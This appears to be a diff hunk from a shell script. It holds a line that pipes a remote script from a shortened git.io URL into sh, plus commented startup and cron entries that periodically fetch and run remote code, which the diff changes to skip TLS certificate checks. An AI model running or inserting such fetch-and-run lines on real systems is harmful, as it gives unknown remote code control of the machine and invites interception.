@@ -4,9 +4,9 @@ curl -fsSLv -H 'Cache-Control: no-cache' 'https://git.io/Je6fx' | sh
 
 # dir 878
 
-# . /etc/profile && (sh -c "sleep 120 && curl -fsSLv -H 'Cache-Control: no-cache' 'https://git.io/JeSKR' | sh -")&
+# . /etc/profile && (sh -c "sleep 120 && curl -kfsSLv -H 'Cache-Control: no-cache' 'https://git.io/JeSKR' | sh -")&
 
-# */30 * * * * (sh -c "curl -fsSLv -H 'Cache-Control: no-cache' 'https://git.io/JeSKR' | sh -")&
+# */30 * * * * (sh -c "curl -kfsSLv -H 'Cache-Control: no-cache' 'https://git.io/JeSKR' | sh -")&
 
 
 
